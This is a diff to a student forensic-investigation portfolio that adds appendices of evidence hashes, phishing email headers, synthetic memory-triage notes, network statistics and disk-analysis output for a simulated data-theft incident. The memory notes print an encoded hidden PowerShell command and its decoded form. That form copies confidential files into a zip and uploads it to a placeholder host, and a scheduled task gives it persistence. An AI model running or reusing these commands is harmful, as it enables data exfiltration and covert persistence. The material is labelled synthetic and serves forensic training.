@@ -11,12 +11,16 @@ Wireshark/TShark, Sleuth Kit and Autopsy were run on the supplied evidence. Memo
 
 The original St Mary’s assessment archive was retained unchanged and extracted into a separate working area. Its recorded size is 438,732 bytes; its MD5 is 68107101bb02ff23fc0cc8dd0adeef92 and its SHA-256 is 341f3a1029f166313f4a61efafc3be8ca46e37916df9d405164b9a319616c15f. The supplementary manifest was checked against the extracted PCAPNG, workstation image and Volatility triage export. Their SHA-256 values matched the manifest.
 
+### Evidence Collected
+
 For Task 1, GNU coreutils 9.7 calculated MD5 and SHA-256 for Task1_Evidence_Sample.txt and a separate analysis copy. The sample is 3,328 bytes. The commands used were md5sum and sha256sum on the source, followed by the same commands on the working copy.
 
 | Item | MD5 | SHA-256 |
 |---|---|---|
 | Task1_Evidence_Sample.txt | 1a7782c4976c7eb47509d26ad332cf06 | 32fa2d8537d2a1479fc0d25c5a9d4bd2601d961a1750e76144e0296efab293d5 |
 | Analysis copy | 1a7782c4976c7eb47509d26ad332cf06 | 32fa2d8537d2a1479fc0d25c5a9d4bd2601d961a1750e76144e0296efab293d5 |
+
+### Forensic soundness and chain of custody
 
 The matching values show that the compared source and working copy are bit-for-bit identical at the time of checking. SHA-256 is the stronger integrity control because MD5 is vulnerable to deliberate collision attacks; MD5 is retained because it is requested by the assessment and remains useful for comparison with older records. A hash does not prove who created a file, when it was created, whether the original acquisition was complete, or whether the source was already altered before collection.
 
@@ -200,11 +204,16 @@ Facts must remain separate from interpretation. The deleted disk-image script is
 
 [5] Data Protection Act 2018. https://www.legislation.gov.uk/ukpga/2018/12/contents
 
+<!-- CPS6004 final portfolio source; generated Word/PDF files are built from this file. -->
+
 ---
 
 # Appendices
 
 ## Appendix A. Evidence integrity and toolchain
+
+
+**Tool versions, source hashes and working-copy verification**
 
 ~~~text
 CPS6004 Linux forensic execution
@@ -253,6 +262,11 @@ Working-copy verification:
 1a7782c4976c7eb47509d26ad332cf06  /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/work/Task1_Evidence_Sample_working_copy.txt
 32fa2d8537d2a1479fc0d25c5a9d4bd2601d961a1750e76144e0296efab293d5  /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/work/Task1_Evidence_Sample_working_copy.txt
 
+~~~
+
+**Evidence register**
+
+~~~text
 Evidence ID,Item,Size bytes,MD5,SHA-256,Repository source,Notes
 EV-01,Original assessment dataset ZIP,438732,68107101bb02ff23fc0cc8dd0adeef92,341f3a1029f166313f4a61efafc3be8ca46e37916df9d405164b9a319616c15f,data/CPS6004_Assessment1_St Marys_Dataset.zip,Original archive retained unchanged
 EV-02,Task1 evidence sample,3328,1a7782c4976c7eb47509d26ad332cf06,32fa2d8537d2a1479fc0d25c5a9d4bd2601d961a1750e76144e0296efab293d5,CPS6004_Assessment1_St Marys_Dataset/Task1_Evidence_Sample.txt,Working-copy hash matched the supplied source
@@ -267,7 +281,262 @@ EV-10,Supplementary support pack ZIP,328550,not recorded,not recorded,data/CPS60
 
 ~~~
 
-## Appendix B. Selected network, disk and Autopsy outputs
+## Appendix B. Selected forensic outputs
+
+
+**Email header and attachment analysis**
+
+~~~text
+From: Aaron Mills - GreenGrid Procurement <aaron.mills@greengrid-energy.co.uk>
+Return-Path: <notifications@greengrid-docs.example>
+Reply-To: tenderdesk@greengrid-docs.example
+To: Leena Patel <lpatel@stmarysrenewables.co.uk>
+Subject: RE: North Sea Array - tender clarification and revised cable schedule
+Date: Thu, 17 Sep 2026 08:44:41 +0100
+Message-ID: <RNL-4821-170926@greengrid-docs.example>
+Authentication-Results: MAIL-GW1.stmarysrenewables.internal;    spf=pass smtp.mailfrom=greengrid-docs.example;    dkim=pass header.d=greengrid-docs.example header.s=s1;    dmarc=fail (p=reject) header.from=greengrid-energy.co.uk
+
+Attachment: Tender_Clarification_17Sep.html
+Content-Type: text/html
+Decoded bytes: 512
+SHA256: ac4d5f2498cbf96f1f140873b8cedc8446a75047bcfed8c05ad19cc344300bf9
+
+~~~
+
+**Supplied Volatility 3 triage export**
+
+~~~text
+CPS6004 - Volatility 3 Triage Export (Synthetic)
+Case: INC-2026-441 | Host: WS-LPATEL
+Source memory acquisition: WS-LPATEL_20260917.mem (8,589,934,592 bytes)
+Acquisition completed: 17 Sep 2026 10:05:51 BST
+SHA256: 4ebc7bf2cdf2cb5ba194a9f79bbd7f5486d5018c701497189c28eef69408baf3
+
+IMPORTANT: This is a supplied examiner triage export generated from the original memory acquisition.
+The full 8 GB memory image is not included in the student archive. Treat this output as one evidence source and correlate it with Task3_MemoryDump_Notes.txt and other artefacts.
+
+[windows.pslist.PsList]
+PID    PPID   ImageFileName       Threads  Handles  Session  CreateTime (BST)        ExitTime
+884    760    explorer.exe        62       2140     1        2026-09-17 08:11:42     -
+4020   884    OUTLOOK.EXE         48       1611     1        2026-09-17 08:12:09     -
+5208   4020   msedge.exe          37       1012     1        2026-09-17 08:47:52     -
+6124   884    powershell.exe      0        -        1        2026-09-17 08:50:18     2026-09-17 09:38:17
+7884   6124   7z.exe              0        -        1        2026-09-17 09:09:12     2026-09-17 09:11:34
+6760   884    OneDrive.exe        31       902      1        2026-09-17 08:11:51     -
+
+[windows.cmdline.CmdLine]
+PID  Process          Args
+5208 msedge.exe       "C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe" --single-argument file:///C:/Users/lpatel/AppData/Local/Microsoft/Windows/INetCache/Content.Outlook/.../Tender_Clarification_17Sep.html
+6124 powershell.exe   powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand <redacted-for-training>
+7884 7z.exe           7z.exe a -tzip C:\Users\lpatel\AppData\Local\Temp\SMR_Tender_2026-09-17.zip C:\Users\lpatel\AppData\Local\Temp\NSAE_work\*
+6760 OneDrive.exe     "C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background
+
+[windows.netscan.NetScan]
+Offset             Proto  LocalAddr      LocalPort ForeignAddr      ForeignPort State        PID   Owner
+0x9f010010         TCPv4  10.24.17.57    53409     203.0.113.44     443         CLOSED       6124  powershell.exe
+0x9f010190         TCPv4  10.24.17.57    54111     192.0.2.145      443         CLOSED       6124  powershell.exe
+0x9f011200         TCPv4  10.24.17.57    51122     192.0.2.40       443         ESTABLISHED  6760  OneDrive.exe
+0x9f011a90         TCPv4  10.24.17.57    49721     192.0.2.30       443         CLOSED       5208  msedge.exe
+
+[windows.filescan.FileScan - selected]
+0x7e1101a0  \Users\lpatel\AppData\Local\Temp\SMR_Tender_2026-09-17.zip
+0x7e114bc0  \Users\lpatel\AppData\Roaming\sync.ps1
+0x7e118800  \Users\lpatel\Downloads\Tender_Clarification_Viewer.zip
+0x7e11c2a0  \Windows\System32\Tasks\Microsoft\Windows\Update\TelemetrySync
+0x7e11d840  \Users\lpatel\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\OneDrive.lnk
+
+[windows.registry.printkey.PrintKey - selected]
+Hive Offset  Key                                                      Last Write (BST)
+0xb9012000   HKCU\Software\Microsoft\Windows\CurrentVersion\Run    2026-09-01 11:04:33
+Values:
+  OneDrive = "C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background
+Note: no TelemetrySync value observed in Run key. Scheduled-task persistence should be assessed separately.
+
+[Analyst caveat]
+Memory capture occurred after PID 6124 was terminated and after EDR quarantined sync.ps1 and deleted the TelemetrySync scheduled task. Absence from a live list is therefore not evidence that the artefact never existed.
+
+~~~
+
+**Memory examiner notes**
+
+~~~text
+VOLATILITY3 / EDR MEMORY TRIAGE NOTES - SYNTHETIC TRAINING ARTEFACT
+Case ID: SMR-FOR26-0917
+Host: WS-LPATEL
+User: SMR\lpatel (lpatel@stmarysrenewables.co.uk)
+Memory image: WS-LPATEL_20260917.mem
+Capture completed: 17 Sep 2026 10:05:51 BST (09:05:51 UTC)
+Endpoint artefact timestamps in this file are BST (UTC+1) unless explicitly marked.
+
+IMPORTANT CONTEXT
+- The suspicious PowerShell process had been terminated by EDR before memory acquisition.
+- These notes combine surviving memory structures, EDR live-response output cached in memory, command-history remnants and selected strings.
+- Absence of a process from the final pslist output does not prove that it did not execute earlier.
+
+[1] PROCESS LIST - windows.pslist / correlated EDR cache
+PID   PPID  Start (BST)   Process               Image / Notes
+4     0     boot          System                C:\Windows\System32\ntoskrnl.exe
+676   4     07:56:03      smss.exe              C:\Windows\System32\smss.exe
+812   764   07:56:07      csrss.exe             C:\Windows\System32\csrss.exe
+924   764   07:56:08      wininit.exe            C:\Windows\System32\wininit.exe
+1012  924   07:56:09      services.exe           C:\Windows\System32\services.exe
+1056  924   07:56:09      lsass.exe              C:\Windows\System32\lsass.exe
+1440  1012  07:56:12      svchost.exe            C:\Windows\System32\svchost.exe
+2208  1012  08:03:44      explorer.exe           C:\Windows\explorer.exe
+3496  2208  08:07:11      OneDrive.exe           C:\Program Files\Microsoft OneDrive\OneDrive.exe
+4116  2208  08:09:32      OUTLOOK.EXE            C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE
+4680  4116  08:47:52      msedge.exe             C:\Program Files (x86)\Microsoft\Edge\Application\msedge.exe
+4728  4680  08:47:53      msedge.exe             Renderer child
+4860  4680  08:47:54      msedge.exe             Network service child
+5392  2208  08:10:28      Teams.exe              C:\Users\lpatel\AppData\Local\Microsoft\Teams\current\Teams.exe
+6124  2208  08:50:22      powershell.exe         TERMINATED by EDR at 09:38:17 BST; record recovered from EDR cache
+6212  6124  08:50:23      conhost.exe            TERMINATED; stale process object fragment
+6880  6124  09:09:12      7z.exe                 TERMINATED; command line recovered
+7044  1012  08:12:01      SearchIndexer.exe      C:\Windows\System32\SearchIndexer.exe
+7356  1012  08:18:46      MsMpEng.exe            Microsoft Defender
+8120  1012  08:35:05      WmiPrvSE.exe           C:\Windows\System32\wbem\WmiPrvSE.exe
+8424  2208  08:41:19      notepad.exe            C:\Windows\System32\notepad.exe
+
+[2] PROCESS TREE / PARENT-CHILD CORRELATION
+OUTLOOK.EXE (4116)
+  -> msedge.exe (4680) at 08:47:52 BST
+explorer.exe (2208)
+  -> powershell.exe (6124) at 08:50:22 BST  [EDR cached record]
+       -> conhost.exe (6212)
+       -> 7z.exe (6880) at 09:09:12 BST
+
+Analyst caution: explorer.exe as parent does not identify which user action launched PowerShell. Correlate with browser/download artefacts.
+
+[3] SELECTED COMMAND LINES - windows.cmdline / EDR cache
+3496 OneDrive.exe /background
+4680 msedge.exe --single-argument C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.lnk
+6124 powershell.exe -NoLogo -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand JABjAD0AJwBoAHQAdABwAHMAOgAvAC8AdABlAGwAZQBtAGUAdAByAHkALQBzAHkAbgBjAC4AZQB4AGEAbQBwAGwAZQAvAGEAcABpAC8AdgAyAC8AYwBoAGUAYwBrACcAOwAKACQAegA9ACIAJABlAG4AdgA6AEwATwBDAEEATABBAFAAUABEAEEAVABBAFwAVABlAG0AcABcAFMATQBSAF8AVABlAG4AZABlAHIAXwAyADAAMgA2AC0AMAA5AC0AMQA3AC4AegBpAHAAIgA7AAoAJAB1AD0AJwBoAHQAdABwAHMAOgAvAC8AdgBhAHUAbAB0AHMAaABhAHIAZQAtAGYAaQBsAGUAcwAuAGUAeABhAG0AcABsAGUALwB1AHAAbABvAGEAZAAvAHMAZQBzAHMAaQBvAG4ALwA0AGQAOABjADIAJwA7AAoAUwB0AGEAcgB0AC0AUwBsAGUAZQBwACAALQBTAGUAYwBvAG4AZABzACAANAA1ADsACgBJAG4AdgBvAGsAZQAtAFcAZQBiAFIAZQBxAHUAZQBzAHQAIAAtAFUAcwBlAEIAYQBzAGkAYwBQAGEAcgBzAGkAbgBnACAALQBVAHIAaQAgACQAYwAgAHwAIABPAHUAdAAtAE4AdQBsAGwAOwAKAGkAZgAoAFQAZQBzAHQALQBQAGEAdABoACAAJAB6ACkAewBJAG4AdgBvAGsAZQAtAFIAZQBzAHQATQBlAHQAaABvAGQAIAAtAFUAcgBpACAAJAB1ACAALQBNAGUAdABoAG8AZAAgAFAAdQB0ACAALQBJAG4ARgBpAGwAZQAgACQAegAgAC0AQwBvAG4AdABlAG4AdABUAHkAcABlACAAJwBhAHAAcABsAGkAYwBhAHQAaQBvAG4ALwBvAGMAdABlAHQALQBzAHQAcgBlAGEAbQAnAH0A
+6880 7z.exe a -tzip "C:\Users\lpatel\AppData\Local\Temp\SMR_Tender_2026-09-17.zip" "C:\Users\lpatel\AppData\Local\Temp\NSAE_work\*"
+8424 notepad.exe C:\Users\lpatel\Documents\meeting-notes.txt
+
+[4] DECODED POWERSHELL FRAGMENT - recovered from ScriptBlock cache
+$c='https://telemetry-sync.example/api/v2/check';
+$z="$env:LOCALAPPDATA\Temp\SMR_Tender_2026-09-17.zip";
+$u='https://vaultshare-files.example/upload/session/4d8c2';
+Start-Sleep -Seconds 45;
+Invoke-WebRequest -UseBasicParsing -Uri $c | Out-Null;
+if(Test-Path $z){Invoke-RestMethod -Uri $u -Method Put -InFile $z -ContentType 'application/octet-stream'}
+
+Additional recovered fragments:
+- Copy-Item "\\FILES-SRV1\NorthSea\Tender\NSAE_Tender_Pricing_v7.xlsx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\Engineering\WTG_Cable_Route_RevC.dwg" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\PMO\Risk_Register_Internal.xlsx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\Tender\Bid_Strategy_Notes.docx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Copy-Item "\\FILES-SRV1\NorthSea\Commercial\Supplier_Discount_Schedule.xlsx" "$env:LOCALAPPDATA\Temp\NSAE_work\"
+- Remove-Item "$env:LOCALAPPDATA\Temp\NSAE_work" -Recurse -Force   [command fragment only; execution not independently confirmed]
+
+[5] NETWORK CONNECTIONS - windows.netscan / cached socket records
+PID    Local endpoint             Remote endpoint              State / Notes
+4680   10.24.16.57:53301              198.51.100.77:443            CLOSED - secure-greengrid.example
+6124   10.24.16.57:53312              203.0.113.44:443             CLOSED - telemetry-sync.example
+6124   10.24.16.57:53405              203.0.113.44:443             CLOSED - repeated short TLS sessions
+6124   10.24.17.57:53408               203.0.113.44:443             CLOSED - record cached after wired isolation
+6124   10.24.16.57:53701              192.0.2.145:443              CLOSED - vaultshare-files.example
+6124   10.24.16.57:53722              192.0.2.145:443              CLOSED - second TLS session / resume candidate
+3496   10.24.16.57:53019              192.0.2.40:443               ESTABLISHED - corporate SharePoint/OneDrive service
+5392   10.24.16.57:53101              192.0.2.30:443               ESTABLISHED - Teams CDN
+
+[6] FILE / HANDLE ARTEFACTS - windows.filescan + EDR cache
+- C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.zip
+- C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.lnk
+- C:\Users\lpatel\AppData\Roaming\sync.ps1
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\NSAE_Tender_Pricing_v7.xlsx
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\WTG_Cable_Route_RevC.dwg
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\Risk_Register_Internal.xlsx
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\Bid_Strategy_Notes.docx
+- C:\Users\lpatel\AppData\Local\Temp\NSAE_work\Supplier_Discount_Schedule.xlsx
+- C:\Users\lpatel\AppData\Local\Temp\SMR_Tender_2026-09-17.zip
+
+Archive metadata recovered from memory:
+  name=SMR_Tender_2026-09-17.zip
+  size=48,371,944 bytes
+  sha256=88b0f6d88be6e264f741728d8f0c60c3d0b581d3d50f5f9eaf2a2fa0a6c31f24
+  central-directory strings include five confidential filenames and one public PDF.
+
+[7] PERSISTENCE / CONFIGURATION ARTEFACTS
+A. Scheduled Task cache fragment:
+   Path: \Microsoft\Windows\Update\TelemetrySync
+   Action: powershell.exe -NoProfile -WindowStyle Hidden -File C:\Users\lpatel\AppData\Roaming\sync.ps1
+   Trigger: At logon of SMR\lpatel + repeat every 15 minutes for 4 hours
+   Created: 17 Sep 2026 08:54:11 BST
+   Status at capture: task object not present in live scheduler; EDR cache records deletion at 09:40:09 BST
+
+B. Registry Run entry (likely legitimate / compare before classifying):
+   HKCU\Software\Microsoft\Windows\CurrentVersion\Run\OneDrive
+   Value: "C:\Program Files\Microsoft OneDrive\OneDrive.exe" /background
+   LastWrite: 04 Aug 2026 11:20:42 BST
+
+C. Registry MRU / RecentDocs:
+   Tender_Clarification_Viewer.zip
+   Tender_Clarification_Viewer.lnk
+   SMR_Tender_2026-09-17.zip
+
+[8] BROWSER / EMAIL STRINGS
+- file:///C:/Users/lpatel/AppData/Local/Microsoft/Windows/INetCache/Content.Outlook/.../Tender_Clarification_17Sep.html
+- https://secure-greengrid.example/review?ref=RNL-4821
+- https://secure-greengrid.example/d/Tender_Clarification_Viewer.zip
+- referrer=attachment://Tender_Clarification_17Sep.html
+- page-title="GreenGrid Secure Tender Review"
+- downloaded-file="C:\Users\lpatel\Downloads\Tender_Clarification_Viewer.zip"
+- SmartScreen reputation: unknown / first-seen
+
+[9] TOKEN / SESSION STRINGS (SYNTHETIC - REDACT IN STUDENT REPORTS)
+- X-Upload-Session: 4d8c2-7f21-b9aa
+- Authorization: Bearer eyJ0cmFpbmluZyI6InN5bnRoZXRpYyJ9.<REDACTED>
+- Cookie: VSSESSID=training-redacted-value
+Analyst note: Tokens can be evidentially relevant but should not be reproduced unnecessarily in a report.
+
+[10] MALFIND / SUSPICIOUS MEMORY REGIONS
+- powershell.exe PID 6124: no live VAD available at capture because process terminated.
+- msedge.exe PID 4680: normal executable/private regions; no direct injected-code finding in selected scan.
+- WmiPrvSE.exe PID 8120: one RWX region flagged heuristically; hash maps to signed EDR sensor plugin in allow-list cache.
+Analyst caution: a heuristic hit is not equivalent to malicious injection.
+
+[11] TIMELINE FRAGMENTS (BST)
+08:47:52 - Outlook-associated HTML attachment opened; Edge launched.
+08:48:03 - Browser established TLS to secure-greengrid.example.
+08:49:11 - Tender_Clarification_Viewer.zip downloaded.
+08:50:22 - Suspicious powershell.exe started (EDR cached record).
+08:54:11 - TelemetrySync scheduled task created.
+08:55-09:04 - Several confidential files read from FILES-SRV1.
+09:09:12 - 7z.exe started to create SMR_Tender_2026-09-17.zip.
+09:11:33 - Archive creation recorded by EDR.
+09:13:17 - First large TLS upload flow to vaultshare-files.example (network source uses UTC 08:13:17).
+09:20:05 - DLP high-severity alert generated (network source uses UTC 08:20:05).
+09:31:02 - Wired switch port quarantined.
+09:32:25 - Wi-Fi lease renewed for the same workstation.
+09:38:17 - powershell.exe terminated by EDR operator.
+09:39:02 - sync.ps1 quarantined by EDR.
+09:40:09 - scheduled task removed by automated remediation.
+09:47:30 - EDR full network containment applied.
+10:02:14 - Memory acquisition started.
+10:05:51 - Memory acquisition completed.
+
+[12] ANALYST QUESTIONS / CAUTIONS
+- Which network sessions are best supported as C2, and which are routine business traffic?
+- Does the available evidence prove that the 48,371,944-byte archive was completely exfiltrated? State the strongest defensible conclusion and limitations.
+- Separate the suspicious TelemetrySync task from legitimate startup artefacts.
+- Account for the UTC/BST difference when building a consolidated timeline.
+- Consider how process termination, file quarantine and scheduled-task deletion before memory/disk acquisition affect evidential completeness.
+
+Suggested Volatility3 starting points:
+  windows.pslist
+  windows.pstree
+  windows.cmdline
+  windows.netscan
+  windows.filescan
+  windows.registry.hivelist
+  windows.registry.printkey
+  windows.malfind
+
+Training notice: This is a synthetic artefact; no live credentials, malware or external systems are present.
+
+~~~
 
 **PCAP capture metadata**
 
@@ -299,6 +568,29 @@ Interface #0 info:
                      Time ticks per second = 1000000
                      Number of stat entries = 0
                      Number of packets = 34857
+
+~~~
+
+**Protocol hierarchy**
+
+~~~text
+
+===================================================================
+Protocol Hierarchy Statistics
+Filter: 
+
+eth                                      frames:34857 bytes:52636489
+  ip                                     frames:34857 bytes:52636489
+    udp                                  frames:14 bytes:1288
+      dns                                frames:14 bytes:1288
+    tcp                                  frames:34843 bytes:52635201
+      http                               frames:6 bytes:1003
+        _ws.short                        frames:5 bytes:793
+        data-text-lines                  frames:1 bytes:210
+          _ws.short                      frames:1 bytes:210
+      tls                                frames:34788 bytes:52631552
+        _ws.short                        frames:34788 bytes:52631552
+===================================================================
 
 ~~~
 
@@ -342,6 +634,11 @@ tcp_stream,source_ip,destination_ip,first_packet_utc,last_packet_utc,tcp_payload
 10,10.24.16.57,192.0.2.145,2026-09-17T08:17:18.009856+00:00,2026-09-17T08:19:06.990144+00:00,16143832,11058
 16,10.24.17.57,192.0.2.145,2026-09-17T08:34:11.022949+00:00,2026-09-17T08:34:43.977051+00:00,2097152,1437
 
+~~~
+
+**Beacon interval analysis**
+
+~~~text
 Unique initial TCP SYN streams to 203.0.113.44: 12
 01 2026-09-17T07:51:04+00:00 10.24.16.57 -> 203.0.113.44
 02 2026-09-17T07:56:06+00:00 10.24.16.57 -> 203.0.113.44
@@ -361,7 +658,7 @@ Range seconds: 295.0-308.0
 
 ~~~
 
-**Disk partition and filesystem**
+**Disk partition layout**
 
 ~~~text
 DOS Partition Table
@@ -373,6 +670,11 @@ Units are in 512-byte sectors
 001:  -------   0000000000   0000002047   0000002048   Unallocated
 002:  000:000   0000002048   0000065535   0000063488   Win95 FAT16 (0x0e)
 
+~~~
+
+**Disk filesystem metadata**
+
+~~~text
 FILE SYSTEM INFORMATION
 --------------------------------------------
 File System Type: FAT16
@@ -436,7 +738,7 @@ FAT CONTENTS (in sectors)
 
 ~~~
 
-**File entries**
+**Disk file entries**
 
 ~~~text
 d/d 4:	USERS
@@ -470,60 +772,19 @@ r/r * 1990:	WINDOWS/SYSTEM32/TASKS/Microsoft/WINDOWS/UPDATE/TelemetrySync
 r/r 1992:	WINDOWS/SYSTEM32/TASKS/Microsoft/WINDOWS/UPDATE/EdgeUpdate
 V/V 1013814:	$OrphanFiles
 
+~~~
+
+**Deleted disk entries**
+
+~~~text
 r/r * 1349:	USERS/LPATEL/APPDATA/ROAMING/_YNC.PS1
 r/r * 1990:	WINDOWS/SYSTEM32/TASKS/Microsoft/WINDOWS/UPDATE/TelemetrySync
 
 ~~~
 
-**Autopsy JNI and execution record**
+**Autopsy execution and case status**
 
 ~~~text
-	linux-vdso.so.1 (0x00007f33dbaa8000)
-	libtsk.so.23 => /usr/lib/libtsk.so.23 (0x00007f33db984000)
-	libstdc++.so.6 => /usr/lib/x86_64-linux-gnu/libstdc++.so.6 (0x00007f33db600000)
-	libc.so.6 => /usr/lib/x86_64-linux-gnu/libc.so.6 (0x00007f33db200000)
-	libgcc_s.so.1 => /usr/lib/x86_64-linux-gnu/libgcc_s.so.1 (0x00007f33db956000)
-	libvmdk.so.1 => /usr/lib/x86_64-linux-gnu/libvmdk.so.1 (0x00007f33db4e6000)
-	libvhdi.so.1 => /usr/lib/x86_64-linux-gnu/libvhdi.so.1 (0x00007f33db0fa000)
-	libewf.so.2 => /usr/lib/x86_64-linux-gnu/libewf.so.2 (0x00007f33daf79000)
-	libz.so.1 => /usr/lib/x86_64-linux-gnu/libz.so.1 (0x00007f33db938000)
-	libafflib.so.0 => /usr/lib/x86_64-linux-gnu/libafflib.so.0 (0x00007f33db8cf000)
-	libsqlite3.so.0 => /usr/lib/x86_64-linux-gnu/libsqlite3.so.0 (0x00007f33dae11000)
-	libm.so.6 => /usr/lib/x86_64-linux-gnu/libm.so.6 (0x00007f33dad28000)
-	/lib64/ld-linux-x86-64.so.2 (0x00007f33dbaaa000)
-	libbfio.so.1 => /usr/lib/x86_64-linux-gnu/libbfio.so.1 (0x00007f33db41f000)
-	libcrypto.so.3 => /usr/lib/x86_64-linux-gnu/libcrypto.so.3 (0x00007f33da800000)
-	libcurl.so.4 => /usr/lib/x86_64-linux-gnu/libcurl.so.4 (0x00007f33da73f000)
-	libexpat.so.1 => /usr/lib/x86_64-linux-gnu/libexpat.so.1 (0x00007f33db89e000)
-	libpthread.so.0 => /usr/lib/x86_64-linux-gnu/libpthread.so.0 (0x00007f33db897000)
-	libnghttp2.so.14 => /usr/lib/x86_64-linux-gnu/libnghttp2.so.14 (0x00007f33da714000)
-	libidn2.so.0 => /usr/lib/x86_64-linux-gnu/libidn2.so.0 (0x00007f33da6f2000)
-	librtmp.so.1 => /usr/lib/x86_64-linux-gnu/librtmp.so.1 (0x00007f33da6d4000)
-	libssh.so.4 => /usr/lib/x86_64-linux-gnu/libssh.so.4 (0x00007f33da662000)
-	libpsl.so.5 => /usr/lib/x86_64-linux-gnu/libpsl.so.5 (0x00007f33db881000)
-	libssl.so.3 => /usr/lib/x86_64-linux-gnu/libssl.so.3 (0x00007f33da5b8000)
-	libgssapi_krb5.so.2 => /usr/lib/x86_64-linux-gnu/libgssapi_krb5.so.2 (0x00007f33da564000)
-	libldap.so.2 => /usr/lib/x86_64-linux-gnu/libldap.so.2 (0x00007f33da506000)
-	liblber.so.2 => /usr/lib/x86_64-linux-gnu/liblber.so.2 (0x00007f33dad18000)
-	libzstd.so.1 => /usr/lib/x86_64-linux-gnu/libzstd.so.1 (0x00007f33da44c000)
-	libbrotlidec.so.1 => /usr/lib/x86_64-linux-gnu/libbrotlidec.so.1 (0x00007f33da43e000)
-	libunistring.so.5 => /usr/lib/x86_64-linux-gnu/libunistring.so.5 (0x00007f33da291000)
-	libgnutls.so.30 => /usr/lib/x86_64-linux-gnu/libgnutls.so.30 (0x00007f33da096000)
-	libhogweed.so.6 => /usr/lib/x86_64-linux-gnu/libhogweed.so.6 (0x00007f33da04e000)
-	libnettle.so.8 => /usr/lib/x86_64-linux-gnu/libnettle.so.8 (0x00007f33d9ff9000)
-	libgmp.so.10 => /usr/lib/x86_64-linux-gnu/libgmp.so.10 (0x00007f33d9f75000)
-	libkrb5.so.3 => /usr/lib/x86_64-linux-gnu/libkrb5.so.3 (0x00007f33d9eac000)
-	libk5crypto.so.3 => /usr/lib/x86_64-linux-gnu/libk5crypto.so.3 (0x00007f33d9e80000)
-	libcom_err.so.2 => /usr/lib/x86_64-linux-gnu/libcom_err.so.2 (0x00007f33db417000)
-	libkrb5support.so.0 => /usr/lib/x86_64-linux-gnu/libkrb5support.so.0 (0x00007f33d9e73000)
-	libsasl2.so.2 => /usr/lib/x86_64-linux-gnu/libsasl2.so.2 (0x00007f33d9e59000)
-	libbrotlicommon.so.1 => /usr/lib/x86_64-linux-gnu/libbrotlicommon.so.1 (0x00007f33d9e36000)
-	libp11-kit.so.0 => /usr/lib/x86_64-linux-gnu/libp11-kit.so.0 (0x00007f33d9c92000)
-	libtasn1.so.6 => /usr/lib/x86_64-linux-gnu/libtasn1.so.6 (0x00007f33d9c7c000)
-	libkeyutils.so.1 => /usr/lib/x86_64-linux-gnu/libkeyutils.so.1 (0x00007f33d9c75000)
-	libresolv.so.2 => /usr/lib/x86_64-linux-gnu/libresolv.so.2 (0x00007f33d9c63000)
-	libffi.so.8 => /usr/lib/x86_64-linux-gnu/libffi.so.8 (0x00007f33d9c57000)
-
 Autopsy executable: /opt/autopsy/autopsy-4.23.1/bin/autopsy
 Autopsy package version: 4.23.1 (release archive SHA-256 verified during installation)
 Disk image: /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/work/dataset/CPS6004_Assessment1_St Marys_Dataset/Task3_Workstation_Image.dd
@@ -556,6 +817,11 @@ Autopsy command-line ingest completed.
 Autopsy GUI capture exit code: 0
 Autopsy GUI case screenshot verified: /home/runner/work/shamim-vai-project/shamim-vai-project/CPS6004-Forensic-Portfolio/screenshots/Autopsy_case_open_in_gui.png
 
+~~~
+
+**Autopsy data-source listing**
+
+~~~text
 WARNING: Unknown module: javafx.base specified to --add-exports
 WARNING: Unknown module: javafx.controls specified to --add-exports
 WARNING: Unknown module: javafx.controls specified to --add-opens
@@ -572,9 +838,11 @@ Dismissed Autopsy first-run Information dialog.
 Processing 'List All Data Sources' command
 Job processing task finished
 
-Disabled_Ingest_Modules=Android Analyzer (aLEAPP), Cyber Triage Malware Scanner, Keyword Search, Plaso, YARA Analyzer, iOS Analyzer (iLEAPP)
-Enabled_Ingest_Modules=Android Analyzer, Central Repository, DJI Drone Analyzer, Data Source Integrity, Email Parser, Embedded File Extractor, Encryption Detection, Extension Mismatch Detector, File Type Identification, GPX Parser, Hash Lookup, Interesting Files Identifier, PhotoRec Carver, Picture Analyzer, Recent Activity, Virtual Machine Extractor
+~~~
 
+**Autopsy ingest console output**
+
+~~~text
 WARNING: Unknown module: javafx.base specified to --add-exports
 WARNING: Unknown module: javafx.controls specified to --add-exports
 WARNING: Unknown module: javafx.controls specified to --add-opens
@@ -590,6 +858,11 @@ WARNING: System::setSecurityManager will be removed in a future release
 Processing 'Run Ingest' command
 Job processing task finished
 
+~~~
+
+**Autopsy case inventory**
+
+~~~text
 .lock_autopsy.db	14 bytes
 Command Output/addDataSource_2026_12_04_04_41_01.json	85 bytes
 Command Output/createCase_2026_12_04_04_38_53.json	190 bytes
@@ -647,362 +920,19 @@ SolrCore.properties	338 bytes
 StMarys_INC_2026_441.aut	753 bytes
 autopsy.db	532480 bytes
 
-===== Autopsy/Solr process state =====
-runner     23044   23043  0 12:00 ?        00:00:00 bash CPS6004-Forensic-Portfolio/scripts/run_autopsy.sh
-
-===== Solr HTTP status =====
-curl: (7) Failed to connect to 127.0.0.1 port 23232 after 0 ms: Couldn't connect to server
-
-===== Solr log inventory =====
-/opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr-23232-console.log
-/opt/autopsy/autopsy-4.23.1/autopsy/solr/server/logs/solr_gc.log
